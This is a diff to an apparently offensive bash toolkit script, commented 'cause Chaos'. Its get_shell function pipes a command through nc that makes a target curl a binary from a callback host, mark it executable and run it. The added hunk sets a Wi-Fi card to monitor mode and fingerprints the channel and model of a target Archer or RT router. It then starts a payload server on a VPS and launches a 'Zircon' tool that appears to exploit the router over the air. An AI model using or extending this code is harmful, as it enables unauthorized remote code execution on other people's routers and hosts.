@@ -1,11 +1,12 @@
 #!/usr/bin/env bash
 
-# Automatically cause Chaos
+# Semi-automatically cause Chaos
 
 DIR="/opt/tools/BlackMarket_Toolkit_12_25"
 REMOTE_CMD_UDP="nohup socat -dd udp4-l:53043,fork,reuseaddr udp4:10.20.10.1:53043 >/dev/null 2>&1 </dev/null &"
 REMOTE_CMD_TCP1="nohup socat -dd tcp4-l:53043,fork,reuseaddr tcp4:10.20.10.1:53043 >/dev/null 2>&1 </dev/null &"
 REMOTE_CMD_TCP2="nohup socat -dd tcp4-l:4343,fork,reuseaddr tcp4:10.20.10.1:4343 >/dev/null 2>&1 </dev/null &"
+ZDIR="/opt/tools/zircon-release/x86_64"
 
 if [[ -d $DIR ]]; then
 		echo "Tools Mounted!"
@@ -281,6 +282,93 @@ get_shell(){
 			echo -e "cd /tmp\ncurl http://"${CB}":53043/a --output a\nchmod +x a\n./a" \
 			| nc -w 3 "${TGTIP}" 53043
 			;;
+
+		*) read -rep "Zircon (y/n): " ZIRC
+			case "${ZIRC}" in 
+				y)	read -rep "Target MAC (blank if none): " TGTMAC 
+					read -rep "Target SSID (blank if none): " TGTSSID
+					read -rep "Callback Server: " SERVER
+					read -rep "Callback Port: " PORT
+					IFACES=$(ip -br a | awk '{print $1}')
+					PS3="Select an Interface: "
+					select iface in $IFACES; do
+						echo "Interface: $iface"
+						break
+					done       
+					SRCMAC=$(iw dev $iface info | awk '/addr/ {print $2}')
+					echo "Source MAC: ${SRCMAC}"
+					sudo ip link set "${iface}" down 
+					sudo iw dev $iface set type monitor
+					sudo ip link set "${iface}" up 
+					read -r CHANNEL MODEL < <(
+					    tshark -i "${iface}" -a duration:10 \
+						-Y "wlan.fc.type_subtype == 5 && wlan.bssid == $TGTMAC" \
+						-T fields \
+						-e wlan.ht.info.primarychannel \
+						-e wps.model_name 
+					)
+					sudo ip link set "${iface}" down 
+					sudo iw dev $iface set type managed
+					sudo ip link set "${iface}" up 
+					echo "Getting Channel and Model:"
+					[[ -z $CHANNEL ]] && read -rep "Input Channel: " CHANNEL
+					[[ -z $MODEL ]] && read -rep "Input Model: " MODEL
+					echo "Channel: $CHANNEL"
+					echo "Model: $MODEL"
+
+					### Case for Model Archer CX23 (US/EU) RT-AX1800 (U/S) 
+					case ${MODEL} in
+						"Archer AX23") read -rep "US or EU: " REGION
+							DEVICE="6"
+							if [[ $REGION == "US" ]]; then
+								FIRMWARE="0"
+							else
+								FIRMWARE="1"
+							fi
+							;;
+
+						"RT-1800") read -rep "U or S: " REGION
+							if [[ $REGION == "U" ]]; then
+								FIRMWARE="0"
+								DEVICE="5"
+							else
+								FIRMWARE="0"
+								DEVICE="11"
+							fi
+							;;
+					esac
+					
+					echo "Creating Download JSON"
+					cat > /opt/tools/zircon-release/x86_64/config_download.json <<EOF  
+{
+    "interface": "${iface}",
+    "channel": "${CHANNEL}",
+    "mac": "${TGTMAC}",
+    "smac": "${SRCMAC}",
+    "device": ${DEVICE},
+    "firmware": ${FIRMWARE},
+    "timeout": 15,
+    "aes_key": "abcdefghijklmnopqrstuvwxyzaaaaaa",
+    "server": "${SERVER}:${PORT}",
+    "filename": "a"
+} 
+EOF
+							scp /opt/tools/zircon-release/x86_64/config_download.json vps:~
+							cd "${ZDIR}" 
+							echo "Starting Server"
+							ssh -qT vps "nohup ./baseband-server -p 8888 -d ./jest/ -k "abcdefghijklmnopqrstuvwxyzaaaaaa" > /dev/null 2>&1 &"
+							sleep 1
+							echo "Sending"
+							sudo ./Zircon download --config config_download.json
+
+
+
+					;;
+				n)
+					echo "Exiting."
+					exit 0
+					;;
+			esac
 	esac
 }
 
